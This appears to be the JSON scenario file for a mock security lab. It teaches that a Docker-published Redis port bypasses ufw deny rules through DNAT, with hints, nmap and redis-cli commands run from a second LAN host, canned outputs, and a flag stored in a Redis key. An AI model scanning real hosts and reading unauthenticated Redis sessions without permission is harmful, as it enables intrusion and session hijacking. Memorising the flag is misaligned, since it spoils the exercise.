@@ -1,0 +1,152 @@
+{
+  "hostname": "db-host-01",
+  "prompt": "assessor@db-host-01:~$ ",
+  "boot": [
+    "[lab] ssh assessor@10.20.5.21 (db-host-01, Ubuntu 24.04, Docker Engine 29.1, ufw active, sudo allowed)",
+    "[lab] second machine on the same LAN: scanner (10.20.5.50). Run commands there with: ssh scanner '<command>'",
+    "[lab] host shell ready (mock mode)"
+  ],
+  "hints": [
+    "Start with what the admins believe: `sudo ufw status`. Then test from somewhere else on the network, because a test from the host itself proves nothing about the LAN.",
+    "From scanner: `ssh scanner 'nmap -Pn -p 22,5432,6379 10.20.5.21'`. Compare the result with the ufw rules.",
+    "Which container publishes 6379, and on which address? `docker ps` shows the bindings; `sudo iptables -t nat -L DOCKER -n` and `sudo iptables -L FORWARD -n` show why ufw never sees the traffic.",
+    "The Redis has no password. From scanner, `redis-cli` can list the keys (`--scan`) and read them. One key looks like an ops note.",
+    "Exact command: ssh scanner 'redis-cli -h 10.20.5.21 get ops:backup-note'"
+  ],
+  "commands": [
+    {
+      "cmd": [
+        "sudo ufw status",
+        "sudo ufw status verbose",
+        "sudo ufw status numbered"
+      ],
+      "out": "Status: active\n\nTo                         Action      From\n--                         ------      ----\n22/tcp                     ALLOW       10.20.5.0/24\n6379/tcp                   DENY        Anywhere\n5432/tcp                   DENY        Anywhere\n6379/tcp (v6)              DENY        Anywhere (v6)\n5432/tcp (v6)              DENY        Anywhere (v6)\n\nAccording to ufw, 6379 is closed."
+    },
+    {
+      "cmd": [
+        "ssh scanner 'nmap -Pn -p 22,5432,6379 10.20.5.21'",
+        "ssh scanner \"nmap -Pn -p 22,5432,6379 10.20.5.21\"",
+        "ssh scanner nmap -Pn -p 22,5432,6379 10.20.5.21",
+        "ssh scanner 'nmap -Pn -p 6379 10.20.5.21'",
+        "ssh scanner \"nmap -Pn -p 6379 10.20.5.21\"",
+        "ssh scanner nmap -Pn -p 6379 10.20.5.21",
+        "ssh scanner 'nmap -p 22,5432,6379 10.20.5.21'",
+        "ssh scanner \"nmap -p 22,5432,6379 10.20.5.21\"",
+        "ssh scanner nmap -p 22,5432,6379 10.20.5.21"
+      ],
+      "out": "Starting Nmap 7.94SVN ( https://nmap.org )\nNmap scan report for db-host-01 (10.20.5.21)\nHost is up (0.00041s latency).\n\nPORT     STATE    SERVICE\n22/tcp   open     ssh\n5432/tcp filtered postgresql\n6379/tcp open     redis\n\nNmap done: 1 IP address (1 host up) scanned in 1.31 seconds\n\n5432 is filtered (ufw drops it). 6379 is open, although ufw denies it too."
+    },
+    {
+      "cmd": [
+        "nmap -Pn -p 22,5432,6379 10.20.5.21",
+        "nmap -Pn -p 6379 10.20.5.21"
+      ],
+      "out": "6379/tcp open  redis\n\nThis ran on db-host-01 itself. Local traffic takes a different path, so it proves nothing about the network: run it from scanner."
+    },
+    {
+      "cmd": [
+        "ssh scanner 'redis-cli -h 10.20.5.21 ping'",
+        "ssh scanner \"redis-cli -h 10.20.5.21 ping\"",
+        "ssh scanner redis-cli -h 10.20.5.21 ping"
+      ],
+      "out": "PONG\n\nAnswered from another machine on the LAN, without a password."
+    },
+    {
+      "cmd": [
+        "ssh scanner 'redis-cli -h 10.20.5.21 --scan'",
+        "ssh scanner \"redis-cli -h 10.20.5.21 --scan\"",
+        "ssh scanner redis-cli -h 10.20.5.21 --scan",
+        "ssh scanner 'redis-cli -h 10.20.5.21 keys '*''",
+        "ssh scanner \"redis-cli -h 10.20.5.21 keys '*'\"",
+        "ssh scanner redis-cli -h 10.20.5.21 keys '*'",
+        "ssh scanner 'redis-cli -h 10.20.5.21 keys *'",
+        "ssh scanner \"redis-cli -h 10.20.5.21 keys *\"",
+        "ssh scanner redis-cli -h 10.20.5.21 keys *"
+      ],
+      "out": "sess:7f1c0e9a42b8\nsess:a03d5be11c47\nsess:e9b2f4d8a610\nops:backup-note\nsess:5c88d1fa07e2"
+    },
+    {
+      "cmd": [
+        "ssh scanner 'redis-cli -h 10.20.5.21 get ops:backup-note'",
+        "ssh scanner \"redis-cli -h 10.20.5.21 get ops:backup-note\"",
+        "ssh scanner redis-cli -h 10.20.5.21 get ops:backup-note",
+        "redis-cli -h 10.20.5.21 get ops:backup-note",
+        "docker exec session-cache redis-cli get ops:backup-note"
+      ],
+      "out": "\"CSL{ufw-said-deny-docker-said-dnat}\""
+    },
+    {
+      "cmd": [
+        "ssh scanner 'redis-cli -h 10.20.5.21 get sess:7f1c0e9a42b8'",
+        "ssh scanner \"redis-cli -h 10.20.5.21 get sess:7f1c0e9a42b8\"",
+        "ssh scanner redis-cli -h 10.20.5.21 get sess:7f1c0e9a42b8"
+      ],
+      "out": "\"{\\\"user\\\":\\\"j.moreau\\\",\\\"role\\\":\\\"admin\\\",\\\"csrf\\\":\\\"[masked]\\\"}\"\n\nLive admin sessions: anyone on the LAN could reuse them. Mask them in your evidence."
+    },
+    {
+      "cmd": [
+        "docker ps",
+        "docker ps --format 'table {{.Names}}\\t{{.Ports}}'"
+      ],
+      "out": "CONTAINER ID   IMAGE           STATUS       PORTS                                         NAMES\n3e9a1c7d5b20   redis:7.4       Up 12 days   0.0.0.0:6379->6379/tcp, [::]:6379->6379/tcp   session-cache\n8b2f0d4e6a13   acme/shop:9.1   Up 12 days                                                 shop-app\n51c7a9e3f2d0   adminer:4.8.1   Up 12 days   127.0.0.1:8080->8080/tcp                      db-admin\n\nsession-cache publishes 6379 on every IPv4 and IPv6 address. db-admin is bound to 127.0.0.1 correctly."
+    },
+    {
+      "cmd": [
+        "sudo ss -lntp",
+        "sudo ss -lntp | grep 6379",
+        "ss -lnt"
+      ],
+      "out": "State  Recv-Q Send-Q Local Address:Port  Peer Address:Port Process\nLISTEN 0      4096       127.0.0.1:8080       0.0.0.0:*     users:((\"docker-proxy\",pid=1712,fd=7))\nLISTEN 0      4096         0.0.0.0:6379       0.0.0.0:*     users:((\"docker-proxy\",pid=1688,fd=7))\nLISTEN 0      4096         0.0.0.0:22         0.0.0.0:*     users:((\"sshd\",pid=801,fd=3))\nLISTEN 0      4096            [::]:6379          [::]:*     users:((\"docker-proxy\",pid=1695,fd=7))"
+    },
+    {
+      "cmd": [
+        "sudo iptables -t nat -L DOCKER -n",
+        "sudo iptables -t nat -L DOCKER -n -v",
+        "sudo iptables -t nat -nL DOCKER"
+      ],
+      "out": "Chain DOCKER (2 references)\ntarget     prot opt source               destination\nDNAT       tcp  --  0.0.0.0/0            0.0.0.0/0            tcp dpt:6379 to:172.17.0.3:6379\nDNAT       tcp  --  0.0.0.0/0            127.0.0.1            tcp dpt:8080 to:172.17.0.5:8080\n\nTraffic to host port 6379 is rewritten to the container (172.17.0.3) in PREROUTING, before any filter rule. From then on it is forwarded traffic, not input."
+    },
+    {
+      "cmd": [
+        "sudo iptables -L FORWARD -n --line-numbers",
+        "sudo iptables -L FORWARD -n",
+        "sudo iptables -nL FORWARD"
+      ],
+      "out": "Chain FORWARD (policy DROP)\nnum  target                     prot opt source       destination\n1    DOCKER-USER                all  --  0.0.0.0/0    0.0.0.0/0\n2    DOCKER-FORWARD             all  --  0.0.0.0/0    0.0.0.0/0\n3    ufw-before-logging-forward all  --  0.0.0.0/0    0.0.0.0/0\n4    ufw-before-forward         all  --  0.0.0.0/0    0.0.0.0/0\n5    ufw-after-forward          all  --  0.0.0.0/0    0.0.0.0/0\n6    ufw-after-logging-forward  all  --  0.0.0.0/0    0.0.0.0/0\n7    ufw-reject-forward         all  --  0.0.0.0/0    0.0.0.0/0\n8    ufw-track-forward          all  --  0.0.0.0/0    0.0.0.0/0\n\nDOCKER-USER runs first, then Docker's own chains, which accept traffic to published ports. ufw's \"deny 6379\" is an INPUT rule and is never consulted."
+    },
+    {
+      "cmd": [
+        "sudo iptables -L DOCKER-USER -n",
+        "sudo iptables -L DOCKER-USER -n -v",
+        "sudo iptables -nL DOCKER-USER"
+      ],
+      "out": "Chain DOCKER-USER (1 references)\ntarget     prot opt source               destination\n\nEmpty: nobody filters forwarded traffic before Docker accepts it."
+    },
+    {
+      "cmd": [
+        "sudo iptables -L ufw-user-input -n",
+        "sudo iptables -nL ufw-user-input"
+      ],
+      "out": "Chain ufw-user-input (1 references)\ntarget     prot opt source               destination\nACCEPT     tcp  --  10.20.5.0/24         0.0.0.0/0            tcp dpt:22\nDROP       tcp  --  0.0.0.0/0            0.0.0.0/0            tcp dpt:6379\nDROP       tcp  --  0.0.0.0/0            0.0.0.0/0            tcp dpt:5432\n\nThe DROP for 6379 is here, on the INPUT path, which DNAT'd packets never take."
+    },
+    {
+      "cmd": [
+        "docker info --format '{{.ServerVersion}}'",
+        "docker version --format '{{.Server.Version}}'"
+      ],
+      "out": "29.1.3"
+    },
+    {
+      "cmd": [
+        "cat /etc/docker/daemon.json"
+      ],
+      "out": "{\n  \"log-opts\": { \"max-size\": \"10m\", \"max-file\": \"3\" }\n}\n\nNo \"ip\" default bind address and no \"firewall-backend\": iptables, binding to all addresses."
+    },
+    {
+      "cmd": [
+        "cat /srv/session-cache/compose.yaml"
+      ],
+      "out": "services:\n  cache:\n    image: redis:7.4\n    container_name: session-cache\n    restart: unless-stopped\n    ports:\n      - \"6379:6379\"   # ufw denies 6379, so this is internal only (ops, 2025)\n\nThe comment shows the belief this finding disproves."
+    }
+  ]
+}
